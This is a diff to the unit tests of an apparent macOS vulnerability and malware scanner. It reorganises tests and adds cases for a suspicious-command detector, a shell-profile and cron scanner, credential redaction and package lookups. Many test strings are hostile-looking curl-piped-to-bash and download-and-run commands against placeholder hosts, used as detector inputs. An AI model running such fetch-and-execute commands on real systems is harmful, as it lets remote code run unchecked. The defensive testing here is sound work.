@@ -24,7 +24,7 @@ from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 sys.path.insert(0, os.path.dirname(os.path.dirname(os.path.abspath(__file__))))
 
 from mvs import (actions, ai, cve_fetcher, fix_matrix, hardening, macutil, malware_scan, matcher, netutil,  # noqa: E402
-                 plural, report, virus_scan)
+                 packages, plural, report, virus_scan)
 from mvs.cve_fetcher import CveStore, FeedSync, MemoryStore, every_product_key, trim_cve  # noqa: E402
 from mvs.inventory import DEMO_INVENTORY, describe_os, parse_brew, parse_install_history, pick_receipts, save_snapshot  # noqa: E402
 from mvs.matcher import Matcher, affected_status, parse_range  # noqa: E402
@@ -102,24 +102,6 @@ class Network(unittest.TestCase):
         threading.Thread(target=serve, daemon=True).start()
         with self.assertRaises(OSError):
             netutil.http_get_bytes('http://127.0.0.1:%d/' % srv.getsockname()[1], timeout=5)
-
-    def test_database_status_with_a_hash_in_the_path(self):
-        import sqlite3
-        try:
-            from mvs import gui
-        except ImportError:
-            self.skipTest('no tkinter')
-        d = os.path.join(tempfile.mkdtemp(dir=os.environ.get('TMPDIR')), 'a#b')
-        os.makedirs(d)
-        self.addCleanup(__import__('shutil').rmtree, os.path.dirname(d))
-        db = sqlite3.connect(os.path.join(d, 'cvedb.sqlite'))
-        db.executescript("CREATE TABLE cves(id); INSERT INTO cves VALUES ('CVE-1');"
-                         "CREATE TABLE sources(checked_at); INSERT INTO sources VALUES (1796680000);")
-        db.commit()
-        db.close()
-        with mock.patch.object(gui, 'DATA', d):
-            self.assertEqual(gui.database_status()[0], 1)
-        self.assertEqual(os.listdir(os.path.dirname(d)), ['a#b'])  # no stray file named "a"
 
 
 class Versions(unittest.TestCase):
@@ -633,7 +615,6 @@ class Inventory(unittest.TestCase):
                 self.assertEqual(firefox_channel(os.path.dirname(os.path.dirname(res))), want)
 
     def test_invisible_characters_leave_names(self):
-        from mvs import macutil
         self.assertEqual(macutil.strip_invisible('\u200eWhatsApp '), 'WhatsApp')
         self.assertIsNotNone(matcher.find_entry(app(macutil.strip_invisible('\u200eWhatsApp'), '2.25')))
 
@@ -819,7 +800,8 @@ class Malware(unittest.TestCase):
         for cmd in bad:
             self.assertTrue(malware_scan.suspicious_command(cmd), cmd)
         good = ['/usr/bin/git fetch', '/opt/homebrew/bin/python3 -m http.server', 'curl -O https://example.com/a.zip',
-                '/bin/sh /Library/Scripts/backup.sh']
+                '/bin/sh /Library/Scripts/backup.sh', 'curl -s http://x | grep sh', 'curl x | tee /tmp/sh.log',
+                'curl x | sudo tee /etc/x', 'echo $(curl -s http://x)', 'ssh host "$(cat x)"']
         for cmd in good:
             self.assertEqual(malware_scan.suspicious_command(cmd), '', cmd)
         # Parts count only in order, so a file name or an earlier argument does not complete a match.
@@ -832,14 +814,22 @@ class Malware(unittest.TestCase):
                     'osascript -e set c to "/tmp/.agent" -e do shell script c',
                     "osascript -e 'set p to \"password\"' -e 'display dialog \"Hi\"'"):
             self.assertTrue(malware_scan.suspicious_command(cmd), repr(cmd))
-        for cmd in ('curl -O https://example.com/a\necho done | sh', 'osascript -e \'display dialog "Hi"\''):
+        for cmd in ('curl -s http://e.x/c |\n\nbash', 'curl -s http://e.x/c | # get\nbash', 'curl -s http://e.x/c |\\\nbash',
+                    'curl -s http://x | /bin/bash', 'curl -s http://x | sudo -E bash', 'curl -s http://x | env sh',
+                    'curl -s http://x |& bash', 'curl -s http://x | "bash"', 'bash -c "$(curl -s http://x)"',
+                    'bash <(curl -s http://x)', 'curl x | /usr/bin/python3'):
+            self.assertTrue(malware_scan.suspicious_command(cmd), repr(cmd))
+        # A lone & runs the line in the background; the next line is a new command.
+        for cmd in ('curl -O https://example.com/a\necho done | sh', 'osascript -e \'display dialog "Hi"\'',
+                    'nohup ./agent &\nls /tmp/x'):
             self.assertEqual(malware_scan.suspicious_command(cmd), '', repr(cmd))
         # Any process sets its own arguments: padding neither hides a match nor stalls the scan.
         self.assertTrue(malware_scan.suspicious_command('/bin/bash -c "' + ' ' * 9000 + 'curl -s http://x | sh"'))
         self.assertTrue(malware_scan.suspicious_command('python3 -c "' + ' ' * 9000 + 'exec(b64decode(1))"'))
         started = time.time()
         for padded in ('python -c x ' * 30000, 'osascript display dialog ' * 20000, 'curl ' * 60000,
-                       'xattr -d com.apple.quarantine ' * 10000, 'nc x ' * 50000):
+                       'xattr -d com.apple.quarantine ' * 10000, 'nc x ' * 50000, 'curl | /' + 'a/' * 50000,
+                       'curl | sudo ' + '-x ' * 50000, 'sh ' + '$( ' * 50000, 'curl |\n' * 50000):
             malware_scan.suspicious_command(padded)
         self.assertLess(time.time() - started, 1)
 
@@ -888,6 +878,25 @@ class Malware(unittest.TestCase):
             s = malware_scan.MalwareScanner()
             s.check_cron()
         self.assertEqual(len(s.findings), 1)
+
+    def test_profiles_and_cron_keep_pipes_whole(self):
+        home = tempfile.mkdtemp(dir=os.environ.get('TMPDIR'))
+        self.addCleanup(__import__('shutil').rmtree, home)
+        with open(os.path.join(home, '.zshrc'), 'w') as f:
+            f.write('export A=1\ncurl -s http://e.x/a\x1e | sh\ncurl -s http://e.x/b |\n\n  # get it\n  bash\n'
+                    'nohup ./agent &\nls /tmp/x\n')
+        with mock.patch.object(malware_scan, 'HOME', home):
+            s = malware_scan.MalwareScanner()
+            s.check_shell_profiles()
+        mine = [f['title'] for f in s.findings if f.get('path', '').startswith(home)]
+        self.assertEqual([t.split(',')[1].strip() for t in mine], ['line 2', 'line 3'])
+        out = '*/5 * * * * curl -s http://e.x/a\x1e | sh\n'
+        with mock.patch.object(malware_scan.macutil, 'run', lambda *a, **k: (True, out, '')), \
+                mock.patch.object(malware_scan.glob, 'glob', lambda p: []):
+            s = malware_scan.MalwareScanner()
+            s.check_cron()
+        self.assertEqual([f['severity'] for f in s.findings], ['High'])
+        self.assertEqual(s.stats['autoruns'], 1)
 
     def test_file_cap_stops_the_whole_check(self):
         home = tempfile.mkdtemp(dir=os.environ.get('TMPDIR'))
@@ -955,6 +964,14 @@ class Malware(unittest.TestCase):
     def test_proxy(self):
         p = malware_scan.parse_scutil_proxy('<dictionary> {\n  HTTPEnable : 1\n  HTTPProxy : 10.0.0.5\n}')
         self.assertEqual((p['HTTPEnable'], p['HTTPProxy']), ('1', '10.0.0.5'))
+
+    def test_autostart_text(self):
+        from mvs.malware_scan import autostart_text
+        self.assertEqual(autostart_text({'autoruns': 24, 'launch_items': 24}),
+                         '24 autostart entries (all launch agents and daemons)')
+        self.assertEqual(autostart_text({'autoruns': 3, 'launch_items': 1}),
+                         '3 autostart entries (1 of them launch agents and daemons)')
+        self.assertEqual(autostart_text({}), 'no autostart entries')
 
 
 class Signatures(unittest.TestCase):
@@ -1152,6 +1169,23 @@ class Hostile(unittest.TestCase):
             self.assertFalse(malware_scan.is_macho(fifo))
             self.assertEqual(malware_scan.sha256_file(fifo), '')
             self.assertEqual(macutil.read_plist(fifo), {})
+            # A report, settings or package file nested too deep is a bad file, not the end of the run.
+            nested = os.path.join(folder, 'report-20991231-235959.json')
+            with open(nested, 'w') as f:
+                f.write('[' * 200000 + ']' * 200000)
+            with self.assertRaises(ValueError):
+                macutil.load_json(nested)
+            os.mkfifo(os.path.join(folder, 'report-20991231-235958.json'))
+            self.assertIsNone(report.compare_with_previous(folder, {'meta': {'host': 'h'},
+                                                                    'vulnerabilities': {'findings': []}}))
+            # The npm global folder belongs to the user too.
+            fifo_json = os.path.join(folder, 'package.json')
+            os.mkfifo(fifo_json)
+            done = []
+            reader = threading.Thread(target=lambda: done.append(packages._read_json(fifo_json)), daemon=True)
+            reader.start()
+            reader.join(5)
+            self.assertEqual(done, [{}])
 
     def test_bad_ioc_file_does_not_stop_the_scan(self):
         with tempfile.TemporaryDirectory() as d:
@@ -1164,7 +1198,6 @@ class Hostile(unittest.TestCase):
                 self.assertEqual(len(s.load_iocs()), count)
 
     def test_saved_mapping_needs_two_names(self):
-        from mvs import matcher
         try:
             self.assertEqual(matcher.use_user_products([{'match': '^x$', 'names': ['ab']},
                                                         {'match': '^x$', 'names': [[1, 2]]},
@@ -1179,7 +1212,6 @@ class Hostile(unittest.TestCase):
         self.assertEqual(report._csv_cell(9.8), 9.8)
 
     def test_tools_only_from_safe_folders(self):
-        from mvs import macutil
         with tempfile.TemporaryDirectory() as d:
             tool = os.path.join(d, 'fakebrew')
             with open(tool, 'w') as f:
@@ -1195,6 +1227,18 @@ class Hostile(unittest.TestCase):
             finally:
                 os.environ['PATH'] = saved
                 os.chmod(d, 0o700)
+
+    def test_system_tools_resolve_only_by_table(self):
+        self.assertEqual(macutil.tool('security'), '/usr/bin/security' if os.path.exists('/usr/bin/security') else '')
+        with tempfile.TemporaryDirectory() as folder:
+            planted = os.path.join(folder, 'notatool')
+            open(planted, 'w').close()
+            cwd = os.getcwd()
+            os.chdir(folder)
+            try:
+                self.assertEqual(macutil.tool('notatool'), '')
+            finally:
+                os.chdir(cwd)
 
 
 class CommandLine(unittest.TestCase):
@@ -1328,74 +1372,76 @@ class CommandLine(unittest.TestCase):
             with mock.patch.object(gui, 'REPORTS', folder):
                 self.assertEqual(gui.latest_report(), (os.path.join(folder, 'report-20261208-090000.json'), {'meta': {}}))
 
-    def test_system_tools_resolve_only_by_table(self):
-        self.assertEqual(macutil.tool('security'), '/usr/bin/security' if os.path.exists('/usr/bin/security') else '')
+
+    def test_packages_lookup_failure_keeps_the_report(self):
+        import macvulnscan
+        args = macvulnscan.parse_args(['--packages'])
+        found = [{'ecosystem': 'npm', 'name': 'x', 'version': '1.0.0', 'location': '/y'}]
+        for error in (netutil.HttpError(429), ValueError('bad JSON'), AttributeError('x')):
+            notes = []
+            with mock.patch.object(macvulnscan.packages, 'collect', return_value=found), \
+                    mock.patch.object(macvulnscan.packages, 'check', side_effect=error), \
+                    mock.patch.object(macvulnscan, 'say'):
+                self.assertIsNone(macvulnscan.run_packages(args, notes))
+            self.assertIn('could not be looked up', notes[0])
+
+    def test_package_action_url_comes_from_the_id(self):
+        self.assertEqual(actions.package_action({'id': 'GHSA-1', 'url': 'file:///Applications/Calculator.app'})['open'],
+                         ('Open advisory', 'https://osv.dev/vulnerability/GHSA-1', False))
+        self.assertIsNone(actions.package_action({'id': '../x y', 'url': 'file:///x'})['open'])
+
+    def test_packages_option_needs_this_mac(self):
+        import macvulnscan
+        with mock.patch('sys.stderr'), self.assertRaises(SystemExit):
+            macvulnscan.parse_args(['--demo', '--packages'])
+        self.assertTrue(macvulnscan.parse_args(['--packages']).packages)
+
+
+    def test_schedule_plist(self):
+        import plistlib
+        import macvulnscan
         with tempfile.TemporaryDirectory() as folder:
-            planted = os.path.join(folder, 'notatool')
-            open(planted, 'w').close()
-            cwd = os.getcwd()
-            os.chdir(folder)
-            try:
-                self.assertEqual(macutil.tool('notatool'), '')
-            finally:
-                os.chdir(cwd)
+            path = os.path.join(folder, 'job.plist')
+            args = macvulnscan.parse_args(['--schedule-plist', path, '--out', 'r', '--skip', 'virus'])
+            with mock.patch.object(macvulnscan, 'say'):
+                self.assertEqual(macvulnscan.main(['--schedule-plist', path, '--out', 'r', '--skip', 'virus']), 0)
+            with open(path, 'rb') as f:
+                job = plistlib.load(f)
+            self.assertEqual(job, macvulnscan.schedule_job(args))
+            cmd = job['ProgramArguments']
+            self.assertTrue(cmd[1].endswith('macvulnscan.py'))
+            self.assertEqual(cmd[cmd.index('--out') + 1], os.path.abspath('r'))
+            self.assertEqual(cmd[-2:], ['--skip', 'virus'])
+            self.assertEqual(job['StartCalendarInterval'], {'Weekday': 1, 'Hour': 9, 'Minute': 0})
+            self.assertFalse(os.path.exists('r'))  # nothing was checked or written besides the plist
+            self.assertNotIn('--packages', cmd)
+            self.assertEqual(macvulnscan.schedule_job(macvulnscan.parse_args(['--packages']))['ProgramArguments'][-1],
+                             '--packages')
 
-    def test_redact_removes_credentials(self):
-        self.assertEqual(ai.redact('curl -H "Authorization: Bearer sk-live-SECRET" https://x | bash'),
-                         'curl -H "Authorization: Bearer [removed]" https://x | bash')
-        self.assertEqual(ai.redact('mysql --password=hunter22 -u root; tool --token abcd1234'),
-                         'mysql --password=[removed] -u root; tool --token [removed]')
-        self.assertEqual(ai.redact('https://h/p?token=abcd1234&x=1'), 'https://h/p?token=[removed]&x=1')
-        for text, want in (('curl https://bob:hunter2pass@example.com/x', 'curl https://bob:[removed]@example.com/x'),
-                           ('AWS_SECRET_ACCESS_KEY=abcd1234xyz', 'AWS_SECRET_ACCESS_KEY=[removed]'),
-                           ('curl -u admin:s3cretpw http://x', 'curl -u admin:[removed] http://x'),
-                           ('mysql -pS3cretPw db', 'mysql -p[removed] db'),
-                           ('password="correct horse battery" x', 'password=[removed] x'),
-                           ('curl -H "Cookie: session=abc123; b=2" x', 'curl -H "Cookie: [removed]" x'),
-                           ('key sk-ant-api03-abcdefghijklmnopqrstuv', 'key [removed]')):
-            self.assertEqual(ai.redact(text), want)
-        for text in ('Update the password manager', 'improper auth: bypass', 'brew upgrade token-tools',
-                     'ssh -p 2222 host', 'mkdir -p /tmp/a', 'the -u flag'):
-            self.assertEqual(ai.redact(text), text)
-        for text, want in (('--password "Sup3rS3cretCutSh', '--password [removed]'),
-                           ('curl --user admin:pw1 x', 'curl --user admin:[removed] x'),
-                           ('sshpass -p hunter22 ssh h', 'sshpass -p [removed] ssh h'),
-                           ('redis-cli -h x -a hunter22 ping', 'redis-cli -h x -a [removed] ping'),
-                           ('set aws_secret_access_key wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY',
-                            'set aws_secret_access_key [removed]'),
-                           ('xoxb-1234567890-abcdefghij', '[removed]'),
-                           ('-----BEGIN RSA PRIVATE KEY-----\nMIIEow\n-----END RSA PRIVATE KEY-----',
-                            '-----BEGIN RSA PRIVATE KEY-----[removed]'),
-                           ('x?X-Amz-Signature=abcd1234&sig=zzzz9', 'x?X-Amz-Signature=[removed]&sig=[removed]'),
-                           ('/Users/alice/Library/x', '/Users/someone/Library/x'),
-                           ('/Users/Shared/x', '/Users/Shared/x'),
-                           ('the secret_key parameter and update_key function', 'the secret_key parameter and update_key function'),
-                           ('Tokenizer::parseError and password reset token: validation',
-                            'Tokenizer::parseError and password reset token: validation'),
-                           ('/usr/local/bin/tokend: started', '/usr/local/bin/tokend: started'),
-                           ('api_key: sk123456789', 'api_key: [removed]'),
-                           ('credential: "x1"', 'credential: [removed]'),
-                           ('curl -b "sid=abcdef123456" x', 'curl -b "[removed]" x'),
-                           ('tar -b 20 -cf x', 'tar -b 20 -cf x'),
-                           ('the Set-Cookie: header. Missing authorization: attackers win',
-                            'the Set-Cookie: header. Missing authorization: attackers win'),
-                           ('Authorization: Basic dXNlcjpwYXNz', 'Authorization: Basic [removed]'),
-                           ('/users/bob/q', '/Users/someone/q')):
-            self.assertEqual(ai.redact(text), want)
-        home = os.path.expanduser('~')
-        self.assertEqual(ai.redact(home.upper().replace('/USERS', '/Users') + '/a'), '~/a')
-        text = ai.redact('Found in %s on %s.' % (os.path.join(home, 'Downloads', 'a.dmg'), platform.node()))
-        self.assertNotIn(home, text)
-        self.assertIn('~/Downloads/a.dmg', text)
-        if len(platform.node()) > 2:
-            self.assertNotIn(platform.node(), text)
-        started = time.time()
-        ai.redact('token' * 20000)
-        ai.redact('authorization:' + ' ' * 40000 + '"')
-        self.assertLess(time.time() - started, 1)
+    def test_old_cve_data_gets_a_note(self):
+        import macvulnscan
+        now = 1_800_000_000
+        self.assertEqual(macvulnscan.stale_note(0, now), '')
+        self.assertEqual(macvulnscan.stale_note(now - 14 * 86400, now), '')
+        note = macvulnscan.stale_note(now - 30 * 86400, now)
+        self.assertIn('30 days old', note)
+        self.assertIn('--no-network', note)
 
+    def test_nothing_checked_is_a_failure(self):
+        import macvulnscan
+        with tempfile.TemporaryDirectory() as folder:
+            snap = os.path.join(folder, 's.json')
+            with open(snap, 'w') as f:
+                json.dump({'software': []}, f)
+            os.makedirs(os.path.join(folder, 'data'))
+            args = macvulnscan.parse_args(['--inventory', snap, '--no-network', '--data-dir',
+                                           os.path.join(folder, 'data'), '--out', folder])
+            with mock.patch.object(macvulnscan, 'say', lambda *a: None), self.assertRaises(RuntimeError):
+                macvulnscan.execute(args)
+
+
+class Packages(unittest.TestCase):
     def test_packages_inventory(self):
-        from mvs import packages
         with tempfile.TemporaryDirectory() as folder:
             site = os.path.join(folder, 'site-packages')
             for d in ('Jinja2-2.10.dist-info', 'jinja2', 'zope.interface-6.0.dist-info', 'old_pkg-1.0.egg-info',
@@ -1415,7 +1461,6 @@ class CommandLine(unittest.TestCase):
             self.assertEqual([(p['name'], p['version']) for p in js], [('@scope/tool', '1.2.3'), ('lodash', '4.17.15')])
 
     def test_packages_osv_lookup(self):
-        from mvs import packages
         pk = [{'ecosystem': 'PyPI', 'name': 'jinja2', 'version': '2.10', 'location': '/x'},
               {'ecosystem': 'npm', 'name': 'left-pad', 'version': '1.0.0', 'location': '/y'}]
         sent = []
@@ -1463,7 +1508,6 @@ class CommandLine(unittest.TestCase):
             self.assertEqual(rows[0][5]['open'][1], 'https://osv.dev/vulnerability/GHSA-1')
 
     def test_packages_odd_osv_answers(self):
-        from mvs import packages
         pk = [{'ecosystem': 'PyPI', 'name': 'foo', 'version': '1.2.0', 'location': '/x'}]
         odd = {'id': 'GHSA-odd', 'aliases': [None, 5, 'CVE-2020-9'], 'summary': 5, 'database_specific': 'HIGH',
                'affected': ['x', {'package': 'foo'}, {'package': {'ecosystem': 'PyPI', 'name': 'foo'},
@@ -1480,7 +1524,6 @@ class CommandLine(unittest.TestCase):
         self.assertEqual(out['findings'][0]['summary'], '')
 
     def test_packages_update_clears_every_range(self):
-        from mvs import packages
         pkg = {'ecosystem': 'PyPI', 'name': 'foo', 'version': '1.2.0', 'location': '/x'}
 
         def record(vid, events):
@@ -1503,80 +1546,6 @@ class CommandLine(unittest.TestCase):
         listed = packages.finding(pkg, {'id': 'V', 'affected': [{'package': {'ecosystem': 'PyPI', 'name': 'foo'},
                                                                  'versions': ['1.2.0', '1.3.0']}]})
         self.assertEqual(packages.by_package([b, listed])[0]['update_to'], '')
-
-    def test_packages_lookup_failure_keeps_the_report(self):
-        import macvulnscan
-        args = macvulnscan.parse_args(['--packages'])
-        found = [{'ecosystem': 'npm', 'name': 'x', 'version': '1.0.0', 'location': '/y'}]
-        for error in (netutil.HttpError(429), ValueError('bad JSON'), AttributeError('x')):
-            notes = []
-            with mock.patch.object(macvulnscan.packages, 'collect', return_value=found), \
-                    mock.patch.object(macvulnscan.packages, 'check', side_effect=error), \
-                    mock.patch.object(macvulnscan, 'say'):
-                self.assertIsNone(macvulnscan.run_packages(args, notes))
-            self.assertIn('could not be looked up', notes[0])
-
-    def test_package_action_url_comes_from_the_id(self):
-        from mvs import actions
-        self.assertEqual(actions.package_action({'id': 'GHSA-1', 'url': 'file:///Applications/Calculator.app'})['open'],
-                         ('Open advisory', 'https://osv.dev/vulnerability/GHSA-1', False))
-        self.assertIsNone(actions.package_action({'id': '../x y', 'url': 'file:///x'})['open'])
-
-    def test_packages_option_needs_this_mac(self):
-        import macvulnscan
-        with mock.patch('sys.stderr'), self.assertRaises(SystemExit):
-            macvulnscan.parse_args(['--demo', '--packages'])
-        self.assertTrue(macvulnscan.parse_args(['--packages']).packages)
-
-    def test_autostart_text(self):
-        from mvs.malware_scan import autostart_text
-        self.assertEqual(autostart_text({'autoruns': 24, 'launch_items': 24}),
-                         '24 autostart entries (all launch agents and daemons)')
-        self.assertEqual(autostart_text({'autoruns': 3, 'launch_items': 1}),
-                         '3 autostart entries (1 of them launch agents and daemons)')
-        self.assertEqual(autostart_text({}), 'no autostart entries')
-
-    def test_schedule_plist(self):
-        import plistlib
-        import macvulnscan
-        with tempfile.TemporaryDirectory() as folder:
-            path = os.path.join(folder, 'job.plist')
-            args = macvulnscan.parse_args(['--schedule-plist', path, '--out', 'r', '--skip', 'virus'])
-            with mock.patch.object(macvulnscan, 'say'):
-                self.assertEqual(macvulnscan.main(['--schedule-plist', path, '--out', 'r', '--skip', 'virus']), 0)
-            with open(path, 'rb') as f:
-                job = plistlib.load(f)
-            self.assertEqual(job, macvulnscan.schedule_job(args))
-            cmd = job['ProgramArguments']
-            self.assertTrue(cmd[1].endswith('macvulnscan.py'))
-            self.assertEqual(cmd[cmd.index('--out') + 1], os.path.abspath('r'))
-            self.assertEqual(cmd[-2:], ['--skip', 'virus'])
-            self.assertEqual(job['StartCalendarInterval'], {'Weekday': 1, 'Hour': 9, 'Minute': 0})
-            self.assertFalse(os.path.exists('r'))  # nothing was checked or written besides the plist
-            self.assertNotIn('--packages', cmd)
-            self.assertEqual(macvulnscan.schedule_job(macvulnscan.parse_args(['--packages']))['ProgramArguments'][-1],
-                             '--packages')
-
-    def test_old_cve_data_gets_a_note(self):
-        import macvulnscan
-        now = 1_800_000_000
-        self.assertEqual(macvulnscan.stale_note(0, now), '')
-        self.assertEqual(macvulnscan.stale_note(now - 14 * 86400, now), '')
-        note = macvulnscan.stale_note(now - 30 * 86400, now)
-        self.assertIn('30 days old', note)
-        self.assertIn('--no-network', note)
-
-    def test_nothing_checked_is_a_failure(self):
-        import macvulnscan
-        with tempfile.TemporaryDirectory() as folder:
-            snap = os.path.join(folder, 's.json')
-            with open(snap, 'w') as f:
-                json.dump({'software': []}, f)
-            os.makedirs(os.path.join(folder, 'data'))
-            args = macvulnscan.parse_args(['--inventory', snap, '--no-network', '--data-dir',
-                                           os.path.join(folder, 'data'), '--out', folder])
-            with mock.patch.object(macvulnscan, 'say', lambda *a: None), self.assertRaises(RuntimeError):
-                macvulnscan.execute(args)
 
 
 class FixActions(unittest.TestCase):
@@ -1728,6 +1697,12 @@ class FakeModelServer(BaseHTTPRequestHandler):
                 self.wfile.write(b'data: %s\n\n' % json.dumps({'choices': [{'delta': delta}]}).encode('utf-8'))
             self.wfile.write(b'data: [DONE]\n\n')
             return
+        if body['model'] == 'endless' and body.get('stream'):
+            self.send_response(200)
+            self.send_header('Content-Type', 'text/event-stream')
+            self.end_headers()
+            self.wfile.write(b'data: ' + b'x' * 50000)
+            return
         self._send(200, {'choices': [{'message': {'content': '<think>which one?</think>{"ok": 1}'}}]})
 
 
@@ -1800,6 +1775,12 @@ class AiClients(unittest.TestCase):
         client.progress = seen.append
         self.assertEqual(client.ask('sys', 'question'), '{"ok": 2}')
         self.assertEqual(seen[0], 'reasoning, 0 tokens')  # the first chunk carries only the role
+
+    def test_stream_lines_have_a_size_limit(self):
+        # Only answer text counted toward the cap, so one endless line was read whole.
+        with mock.patch.object(ai, 'MAX_ANSWER', 1000):
+            with self.assertRaisesRegex(ai.ModelError, 'more than'):
+                ai.make_client('local', self.url, 'endless').ask('sys', 'question')
 
     def test_hosted_api_parameters(self):
         FakeModelServer.reject_max_tokens = True
@@ -2030,6 +2011,60 @@ class AiMisc(unittest.TestCase):
         self.assertIn('brew upgrade --cask widget-pro', text)
         self.assertIn('macOS', ai.EXPLAIN_SYSTEM)
 
+    def test_redact_removes_credentials(self):
+        self.assertEqual(ai.redact('curl -H "Authorization: Bearer sk-live-SECRET" https://x | bash'),
+                         'curl -H "Authorization: Bearer [removed]" https://x | bash')
+        self.assertEqual(ai.redact('mysql --password=hunter22 -u root; tool --token abcd1234'),
+                         'mysql --password=[removed] -u root; tool --token [removed]')
+        self.assertEqual(ai.redact('https://h/p?token=abcd1234&x=1'), 'https://h/p?token=[removed]&x=1')
+        for text, want in (('curl https://bob:hunter2pass@example.com/x', 'curl https://bob:[removed]@example.com/x'),
+                           ('AWS_SECRET_ACCESS_KEY=abcd1234xyz', 'AWS_SECRET_ACCESS_KEY=[removed]'),
+                           ('curl -u admin:s3cretpw http://x', 'curl -u admin:[removed] http://x'),
+                           ('mysql -pS3cretPw db', 'mysql -p[removed] db'),
+                           ('password="correct horse battery" x', 'password=[removed] x'),
+                           ('curl -H "Cookie: session=abc123; b=2" x', 'curl -H "Cookie: [removed]" x'),
+                           ('key sk-ant-api03-abcdefghijklmnopqrstuv', 'key [removed]')):
+            self.assertEqual(ai.redact(text), want)
+        for text in ('Update the password manager', 'improper auth: bypass', 'brew upgrade token-tools',
+                     'ssh -p 2222 host', 'mkdir -p /tmp/a', 'the -u flag'):
+            self.assertEqual(ai.redact(text), text)
+        for text, want in (('--password "Sup3rS3cretCutSh', '--password [removed]'),
+                           ('curl --user admin:pw1 x', 'curl --user admin:[removed] x'),
+                           ('sshpass -p hunter22 ssh h', 'sshpass -p [removed] ssh h'),
+                           ('redis-cli -h x -a hunter22 ping', 'redis-cli -h x -a [removed] ping'),
+                           ('set aws_secret_access_key wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY',
+                            'set aws_secret_access_key [removed]'),
+                           ('xoxb-1234567890-abcdefghij', '[removed]'),
+                           ('-----BEGIN RSA PRIVATE KEY-----\nMIIEow\n-----END RSA PRIVATE KEY-----',
+                            '-----BEGIN RSA PRIVATE KEY-----[removed]'),
+                           ('x?X-Amz-Signature=abcd1234&sig=zzzz9', 'x?X-Amz-Signature=[removed]&sig=[removed]'),
+                           ('/Users/alice/Library/x', '/Users/someone/Library/x'),
+                           ('/Users/Shared/x', '/Users/Shared/x'),
+                           ('the secret_key parameter and update_key function', 'the secret_key parameter and update_key function'),
+                           ('Tokenizer::parseError and password reset token: validation',
+                            'Tokenizer::parseError and password reset token: validation'),
+                           ('/usr/local/bin/tokend: started', '/usr/local/bin/tokend: started'),
+                           ('api_key: sk123456789', 'api_key: [removed]'),
+                           ('credential: "x1"', 'credential: [removed]'),
+                           ('curl -b "sid=abcdef123456" x', 'curl -b "[removed]" x'),
+                           ('tar -b 20 -cf x', 'tar -b 20 -cf x'),
+                           ('the Set-Cookie: header. Missing authorization: attackers win',
+                            'the Set-Cookie: header. Missing authorization: attackers win'),
+                           ('Authorization: Basic dXNlcjpwYXNz', 'Authorization: Basic [removed]'),
+                           ('/users/bob/q', '/Users/someone/q')):
+            self.assertEqual(ai.redact(text), want)
+        home = os.path.expanduser('~')
+        self.assertEqual(ai.redact(home.upper().replace('/USERS', '/Users') + '/a'), '~/a')
+        text = ai.redact('Found in %s on %s.' % (os.path.join(home, 'Downloads', 'a.dmg'), platform.node()))
+        self.assertNotIn(home, text)
+        self.assertIn('~/Downloads/a.dmg', text)
+        if len(platform.node()) > 2:
+            self.assertNotIn(platform.node(), text)
+        started = time.time()
+        ai.redact('token' * 20000)
+        ai.redact('authorization:' + ' ' * 40000 + '"')
+        self.assertLess(time.time() - started, 1)
+
 
 try:
     from mvs import gui
@@ -2101,6 +2136,24 @@ class Window(unittest.TestCase):
         self.assertIn('Note: Guests lose access', rows[3][4])
         self.assertTrue(fv[5]['admin'] and fv[5]['run'])
         self.assertEqual(rows[1][5]['open'], actions.PRIVACY_SECURITY)
+
+    def test_database_status_with_a_hash_in_the_path(self):
+        import sqlite3
+        try:
+            from mvs import gui
+        except ImportError:
+            self.skipTest('no tkinter')
+        d = os.path.join(tempfile.mkdtemp(dir=os.environ.get('TMPDIR')), 'a#b')
+        os.makedirs(d)
+        self.addCleanup(__import__('shutil').rmtree, os.path.dirname(d))
+        db = sqlite3.connect(os.path.join(d, 'cvedb.sqlite'))
+        db.executescript("CREATE TABLE cves(id); INSERT INTO cves VALUES ('CVE-1');"
+                         "CREATE TABLE sources(checked_at); INSERT INTO sources VALUES (1796680000);")
+        db.commit()
+        db.close()
+        with mock.patch.object(gui, 'DATA', d):
+            self.assertEqual(gui.database_status()[0], 1)
+        self.assertEqual(os.listdir(os.path.dirname(d)), ['a#b'])  # no stray file named "a"
 
 
 if __name__ == '__main__':
